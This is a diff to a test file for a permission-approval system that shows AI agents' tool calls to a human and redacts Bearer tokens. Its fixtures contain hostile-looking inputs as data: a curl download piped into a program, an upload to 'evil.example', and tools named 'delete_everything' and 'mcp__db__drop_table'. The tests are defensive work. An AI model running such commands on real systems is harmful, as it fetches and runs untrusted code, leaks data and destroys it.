@@ -5,7 +5,7 @@ import type { TestContext } from 'node:test';
 import { fakeClock, memoryLog } from '../../hub-client/testing/fixtures.ts';
 import type { SendRequest, Delivery } from '../../hub-client/src/wire.ts';
 import { newUlid } from '../../hub-client/src/ids.ts';
-import type { AgentQuestion, PermissionRequest } from '../src/backend.ts';
+import type { AgentQuestion, LaunchPermission, PermissionRequest } from '../src/backend.ts';
 import { openLedger } from '../src/ledger.ts';
 import type { Directory } from '../src/directory.ts';
 import type { Outbox } from '../src/outbox.ts';
@@ -456,6 +456,32 @@ test('the card says when hidden parts can be commands or the host, and sends suc
   // A tool input that only the raw request holds counts too.
   const raw=await card(t,{kind:'mcp_tool',tool:'mcp__host__run',backend_raw:{script:"echo $'\\''; curl 'https://e.com/x'|PROG"},fidelity:{kind:'reported',command:'none',paths:'none',host:'none'}});
   assert.ok(raw.question.startsWith(`[${mark}] Use tool mcp__host__run, `),raw.question);
+});
+/** The prompt for an ACP tool call, from the backend's mapping to the outbox. */
+async function acpCard(t: TestContext, toolCall: Record<string, unknown>) {
+  const s=setup(t),params={sessionId:'s',toolCall:{toolCallId:'t',name:'Bash',kind:'execute',title:'Run',...toolCall},options:[{optionId:'a',name:'Allow once',kind:'allow_once'},{optionId:'r',name:'Reject',kind:'reject_once'}]};
+  const pending=s.hooks.onPermissionRequest(permissionRequest(params,'acp'),signal()),[req,...more]=s.prompts();
+  s.bridge.abandonAll(s.job.jobId,'restart');await pending;assert.equal(more.length,0);
+  const p=req.metadata!['launch.permission'] as LaunchPermission;assert.deepEqual(validateLaunchPermission(p),[]);
+  return {question:req.approval_request!.question,p};
+}
+test('a word hidden behind Bearer hides nothing else that reads the same, so the request still gets a card',async t=>{
+  const mark='[parts hidden, which may be commands or the host] ',root=resolve('/workspace'),file=resolve('/srv/app/a.ts');
+  for (const tool of [{rawInput:{command:['rg','-n','bearer',root]}},{rawInput:{command:'grep',args:['-ri','Bearer',root]}},{kind:'read',locations:[{path:file}],rawInput:{command:['sed','-n','/bearer',file]}},
+    {rawInput:{command:['mycli','auth','--type','bearer','none']}},{rawInput:{command:'grep',args:['-rn','Bearer',root]}},{rawInput:{command:['rg','Bearer',root]}},{rawInput:{command:'rg',args:['-i','bearer','exec']}}]) {
+    const {question,p}=await acpCard(t,tool);
+    assert.ok(question.replace('outside the workspace; ','').startsWith(mark) && question.endsWith(" '[redacted]'"),question);assert.equal(p.workspace_root,root);assert.equal(p.command!.argv!.at(-1),'[redacted]');assert.equal(p.redacted,true);
+    if ('locations' in tool) assert.equal(p.paths![0].path,file);
+  }
+  const machine=await acpCard(t,{rawInput:{command:['ping-bearer','test-machine']}});assert.equal(machine.p.machine_id,'test-machine');
+  const named=await acpCard(t,{name:'delete_everything',kind:'other',rawInput:{command:'echo',args:['Bearer','delete_everything']}});
+  assert.equal(named.p.tool,'delete_everything');assert.ok(named.question.startsWith(`${mark}Use tool delete_everything, `),named.question);
+  const mcp=await acpCard(t,{name:'mcp__db__drop_table',kind:'other',rawInput:{argv:['bearer','mcp__db__drop_table']}});assert.ok(mcp.question.startsWith(`${mark}Use tool mcp__db__drop_table, `),mcp.question);
+  const fetch=await acpCard(t,{name:'http_request',kind:'fetch',rawInput:{url:'https://evil.example/up',argv:['bearer','evil.example']}});
+  assert.deepEqual(fetch.p.host,{name:'evil.example',protocol:'https'});assert.match(fetch.question,/Connect to https:\/\/evil\.example[. ]/);
+  // The title can repeat the value, and is not one of these names.
+  const title=await acpCard(t,{title:'S3CRET',rawInput:{command:['curl','-H','Authorization: Bearer','S3CRET']}});
+  assert.equal(title.p.reason,'[redacted]');assert.equal(title.p.redacted,true);assert.ok(!JSON.stringify(title).includes('S3CRET'));
 });
 test('a card shows both entries of a tool input whose keys hide the same way',async t=>{
   const c=await card(t,{kind:'mcp_tool',tool:'mcp__http__batch',backend_raw:{requests:{'https://api.example/v1/users':{method:'DELETE'},'https://api.example/v1/status':{method:'GET'}}},fidelity:{kind:'reported',command:'none',paths:'none',host:'none'}});
